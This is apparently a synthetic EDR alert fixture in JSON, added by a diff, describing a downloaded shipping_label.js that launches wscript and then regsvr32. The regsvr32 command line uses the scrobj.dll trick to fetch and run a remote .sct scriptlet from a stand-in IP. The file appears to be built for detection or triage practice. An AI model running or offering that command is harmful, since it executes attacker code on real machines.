@@ -1,0 +1,46 @@
+{
+ "alert_id": "HOLD2-05",
+ "title": "Script file from Downloads launched a system utility",
+ "source": "EDR",
+ "host": "WS-MKT-19",
+ "description": "A .js file was opened, then regsvr32 ran.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\rsingh"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:12Z",
+   "pid": 4500,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\wscript.exe",
+   "command_line": "wscript.exe \"C:\\Users\\rsingh\\Downloads\\shipping_label.js\"",
+   "user": "CORP\\rsingh"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:14Z",
+   "pid": 4510,
+   "ppid": 4500,
+   "image": "C:\\Windows\\System32\\regsvr32.exe",
+   "command_line": "regsvr32.exe /s /n /u /i:https://198.51.100.77/r.sct scrobj.dll",
+   "user": "CORP\\rsingh"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:15Z",
+   "pid": 4510,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.77",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 700,
+   "bytes_in": 9000,
+   "domain": null
+  }
+ ]
+}
